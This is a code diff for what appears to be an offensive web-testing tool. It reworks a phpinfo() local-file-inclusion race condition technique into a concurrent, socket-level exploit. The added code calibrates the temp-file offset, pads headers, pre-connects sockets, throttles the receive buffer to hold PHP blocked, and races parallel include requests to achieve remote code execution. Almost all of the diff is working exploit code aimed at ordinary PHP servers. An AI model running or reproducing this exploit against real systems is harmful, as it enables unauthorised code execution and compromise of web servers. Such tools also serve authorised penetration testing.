@@ -28,11 +28,13 @@ class RaceConditionTechnique(BaseTechnique):
     technique_id = 'RC'
     technique_name = 'race condition'
 
-    DUMMY_FILES = 30
-    DUMMY_SIZE = 5000
-    HEADER_PADDING = 5000
-    MAX_ATTEMPTS = 400
-    LFI_THREADS = 15
+    DUMMY_FILES = 20
+    DUMMY_SIZE = 100
+    HEADER_PADDING = 4000
+    MAX_ATTEMPTS = 200
+    LFI_THREADS = 5
+    EXTRA_HEADERS = 0
+    RACE_CONCURRENCY = 20
 
     def test(self, parts, injection_index, http_method, param_label=None):
         param_name = param_label or f'#{injection_index + 1}*'
@@ -87,6 +89,10 @@ class RaceConditionTechnique(BaseTechnique):
         if cfg.target.cookie:
             cookie_line = f'{cfg.target.cookie}; {cookie_line}'
 
+        extra_hdrs = ''
+        for i in range(self.EXTRA_HEADERS):
+            extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
+
         headers = (
             f"POST {uri}{'&' if query else '?'}pad={pad} HTTP/1.1\r\n"
             f"Host: {parsed.netloc}\r\n"
@@ -95,6 +101,11 @@ class RaceConditionTechnique(BaseTechnique):
             f"Accept-Language: {pad}\r\n"
             f"User-Agent: {pad}\r\n"
             f"Pragma: {pad}\r\n"
+            f"Referer: http://{parsed.netloc}/{pad}\r\n"
+            f"Cache-Control: {pad}\r\n"
+            f"Accept-Charset: {pad}\r\n"
+            f"Accept-Encoding: {pad}\r\n"
+            f"{extra_hdrs}"
             f"Content-Type: multipart/form-data; boundary={boundary}\r\n"
             f"Content-Length: {len(body_bytes)}\r\n"
             f"Connection: close\r\n"
@@ -102,33 +113,93 @@ class RaceConditionTechnique(BaseTechnique):
         )
         req_bytes = headers.encode() + body_bytes
 
+        # Phase 1: calibrate — find the byte offset of tmp_name
+        self.logger.debug("calibrating tmp_name offset in phpinfo response...")
+        offset = self._calibrate_offset(parsed, req_bytes)
+        if offset is None:
+            self.logger.info(
+                "could not find tmp_name in phpinfo response "
+                "(file_uploads may be disabled)")
+            return None
+        self.logger.debug(f"tmp_name offset: {offset}")
+
+        # Phase 2: race with concurrent phpinfo uploads.
+        # Running multiple phpinfo uploads in parallel puts load on
+        # the server, slowing down PHP output and widening the race
+        # window.  LFI results are checked asynchronously.
         max_attempts = self.config.race_count
+        concurrency = min(self.RACE_CONCURRENCY, max_attempts)
+        found = threading.Event()
+        read_only_flag = threading.Event()
+        result_holder = [None]
+        attempt_counter = [0]
+        counter_lock = threading.Lock()
 
-        for attempt in range(1, max_attempts + 1):
-            if attempt % 50 == 0:
-                self.logger.debug(
-                    f"phpinfo race: {attempt}/{max_attempts} attempts...")
+        def race_worker():
+            while not found.is_set() and not read_only_flag.is_set():
+                with counter_lock:
+                    attempt_counter[0] += 1
+                    num = attempt_counter[0]
+                    if num > max_attempts:
+                        return
+                r = self._phpinfo_race_attempt(
+                    parsed, req_bytes, offset, parts, idx,
+                    http_method, param_name, marker, php_code,
+                    read_only_flag=read_only_flag)
+                if r == 'Q':
+                    found.set()
+                    result_holder[0] = 'Q'
+                    return
+                if isinstance(r, Finding):
+                    result_holder[0] = r
+                    found.set()
+                    return
 
-            result = self._phpinfo_race_attempt(
-                parsed, req_bytes, parts, idx,
-                http_method, param_name, marker)
-            if result == 'Q':
-                return 'Q'
-            if isinstance(result, Finding):
-                self.logger.info(
-                    f"{http_method} parameter '{param_name}' is vulnerable to "
-                    f"phpinfo() LFI race condition — remote code execution "
-                    f"achieved via temp file inclusion! "
-                    f"(won on attempt {attempt})", bold=True)
-                return result
+        progress_shown = [0]
+        threads = []
+        for _ in range(concurrency):
+            t = threading.Thread(target=race_worker, daemon=True)
+            t.start()
+            threads.append(t)
+
+        for t in threads:
+            while t.is_alive():
+                t.join(timeout=2)
+                cur = attempt_counter[0]
+                if cur - progress_shown[0] >= 50:
+                    progress_shown[0] = cur
+                    self.logger.debug(
+                        f"phpinfo race: {cur}/{max_attempts} "
+                        f"attempts...")
+                if found.is_set():
+                    break
+            if found.is_set():
+                break
+
+        if isinstance(result_holder[0], Finding):
+            won_at = attempt_counter[0]
+            self.logger.info(
+                f"{http_method} parameter '{param_name}' is vulnerable to "
+                f"phpinfo() LFI race condition — remote code execution "
+                f"achieved via temp file inclusion! "
+                f"(won on attempt {won_at})", bold=True)
+            return result_holder[0]
+        if result_holder[0] == 'Q':
+            return 'Q'
+        if read_only_flag.is_set():
+            self.logger.info(
+                f"phpinfo race condition: target reads file "
+                f"content but does not execute PHP code "
+                f"(file_get_contents, not include)")
+            return None
 
         self.logger.info(
             f"phpinfo race condition: failed to win the race "
             f"in {max_attempts} attempts")
         return None
 
-    def _phpinfo_race_attempt(self, parsed, req_bytes, parts, idx,
-                               http_method, param_name, marker):
+    def _calibrate_offset(self, parsed, req_bytes):
+        """Send one phpinfo request and find the byte offset of tmp_name."""
         try:
             conn = socket.create_connection(
                 (parsed.domain, parsed.port),
@@ -141,13 +212,7 @@ class RaceConditionTechnique(BaseTechnique):
 
         try:
             conn.sendall(req_bytes)
-
-            # Read response chunks until we find tmp_name.
-            # The target file is first in the multipart, so its
-            # $_FILES entry appears early.  Many dummy files follow,
-            # keeping the phpinfo script alive while we race.
             data = b''
-            tmp_name = None
             while True:
                 try:
                     chunk = conn.recv(8192)
@@ -156,31 +221,195 @@ class RaceConditionTechnique(BaseTechnique):
                 if not chunk:
                     break
                 data += chunk
+        finally:
+            conn.close()
 
-                tmp_name = self._find_tmp_name(data)
-                if tmp_name:
-                    # STOP reading — TCP back-pressure keeps
-                    # the phpinfo script blocked on output,
-                    # which keeps the temp file alive.
+        text = data.decode(errors='replace')
+        pos = text.find('[tmp_name]')
+        if pos == -1:
+            pos = text.find('tmp_name</td>')
+        if pos == -1:
+            return None
+        return pos
+
+    def _phpinfo_race_attempt(self, parsed, req_bytes, offset,
+                               parts, idx, http_method,
+                               param_name, marker,
+                               php_code='',
+                               read_only_flag=None):
+        cfg = self.config
+        target = cfg.target.parsed_url
+
+        # Pre-connect LFI sockets BEFORE sending the phpinfo request.
+        # This eliminates TCP handshake latency from the race window.
+        lfi_conns = []
+        for _ in range(self.LFI_THREADS):
+            try:
+                s = socket.create_connection(
+                    (target.domain, target.port),
+                    timeout=cfg.timeout)
+                if target.protocol == 'https':
+                    s = SSL_CONTEXT.wrap_socket(
+                        s, server_hostname=target.domain)
+                lfi_conns.append(s)
+            except (OSError, socket.timeout):
+                pass
+
+        if not lfi_conns:
+            return None
+
+        try:
+            phpinfo_conn = socket.create_connection(
+                (parsed.domain, parsed.port),
+                timeout=cfg.timeout)
+            # Tiny receive buffer creates TCP back-pressure: when we
+            # stop reading, the server's send buffer fills quickly and
+            # PHP blocks on write(), keeping the temp file alive.
+            try:
+                phpinfo_conn.setsockopt(
+                    socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
+            except OSError:
+                pass
+            if parsed.protocol == 'https':
+                phpinfo_conn = SSL_CONTEXT.wrap_socket(
+                    phpinfo_conn, server_hostname=parsed.domain)
+        except (OSError, socket.timeout):
+            for s in lfi_conns:
+                s.close()
+            return None
+
+        try:
+            phpinfo_conn.sendall(req_bytes)
+
+            # Read exactly to offset + 512 to find tmp_name
+            read_target = offset + 512
+            data = b''
+            while len(data) < read_target:
+                try:
+                    chunk = phpinfo_conn.recv(read_target - len(data))
+                except (socket.timeout, OSError):
                     break
+                if not chunk:
+                    break
+                data += chunk
 
+            tmp_name = self._find_tmp_name(data)
             if not tmp_name:
                 return None
 
-            self.logger.debug(f"found tmp_name: {tmp_name}")
+            # Build the LFI HTTP request
+            lfi_req = self._build_lfi_request(
+                tmp_name, parts, idx, http_method)
 
-            # Fire multiple parallel LFI requests to maximise
-            # the chance of hitting the race window.
-            return self._parallel_lfi(
-                tmp_name, parts, idx, http_method,
-                param_name, marker, self.LFI_THREADS,
-                'phpinfo race condition')
+            # Fire LFI on all pre-connected sockets simultaneously
+            return self._fire_preconnected_lfi(
+                lfi_conns, lfi_req, marker, php_code,
+                http_method, param_name, tmp_name,
+                read_only_flag=read_only_flag)
         except KeyboardInterrupt:
             return 'Q'
         finally:
-            # Closing the phpinfo connection lets PHP clean up
-            # the temp file — but we already fired LFI above.
-            conn.close()
+            phpinfo_conn.close()
+            for s in lfi_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+    def _build_lfi_request(self, tmp_name, parts, idx, http_method):
+        """Build the raw HTTP request for the LFI include."""
+        from lib.tamper import apply_tampers
+        from lib.techniques.base import combine_injection
+
+        cfg = self.config
+        target = cfg.target.parsed_url
+        full_payload = cfg.prefix + tmp_name + cfg.suffix
+        full_payload = apply_tampers(cfg.tamper_names, full_payload)
+        test_case = combine_injection(full_payload, idx, parts)
+
+        uri = target.uri
+        base_query = target.query.replace('*', '') if target.query else ''
+
+        cookie_hdr = ''
+        if cfg.target.cookie:
+            cookie_hdr = f"Cookie: {cfg.target.cookie}\r\n"
+
+        if http_method == 'GET':
+            if base_query:
+                get_uri = f"{uri}?{base_query}&{test_case}"
+            else:
+                get_uri = f"{uri}?{test_case}"
+            return (
+                f"GET {get_uri} HTTP/1.1\r\n"
+                f"Host: {target.netloc}\r\n"
+                f"{cookie_hdr}"
+                f"Connection: close\r\n"
+                f"\r\n"
+            ).encode()
+        else:
+            body = test_case.encode()
+            req_uri = uri
+            if base_query:
+                req_uri = f"{uri}?{base_query}"
+            return (
+                f"POST {req_uri} HTTP/1.1\r\n"
+                f"Host: {target.netloc}\r\n"
+                f"{cookie_hdr}"
+                f"Content-Type: application/x-www-form-urlencoded\r\n"
+                f"Content-Length: {len(body)}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            ).encode() + body
+
+    def _fire_preconnected_lfi(self, conns, lfi_req, marker,
+                                php_code, http_method,
+                                param_name, payload,
+                                read_only_flag=None):
+        """Send LFI request on pre-connected sockets and check results."""
+        found = threading.Event()
+        result_holder = [None]
+        marker_b = marker.encode()
+        php_tag_b = php_code.encode() if php_code else b''
+
+        def worker(sock):
+            if found.is_set():
+                return
+            try:
+                sock.settimeout(3)
+                sock.sendall(lfi_req)
+                data = b''
+                while len(data) < 65536:
+                    chunk = sock.recv(4096)
+                    if not chunk:
+                        break
+                    data += chunk
+                    if marker_b in data:
+                        if php_tag_b and php_tag_b in data:
+                            if read_only_flag is not None:
+                                read_only_flag.set()
+                            return
+                        result_holder[0] = Finding(
+                            http_method=http_method,
+                            param_name=param_name,
+                            technique_type='phpinfo race condition',
+                            payload=payload,
+                            move=0,
+                        )
+                        found.set()
+                        return
+            except (OSError, socket.timeout):
+                pass
+
+        threads = []
+        for sock in conns:
+            t = threading.Thread(target=worker, args=(sock,),
+                                 daemon=True)
+            t.start()
+            threads.append(t)
+        for t in threads:
+            t.join(timeout=5)
+
+        return result_holder[0] if found.is_set() else None
 
     # ------------------------------------------------------------------
     # Parallel LFI helper
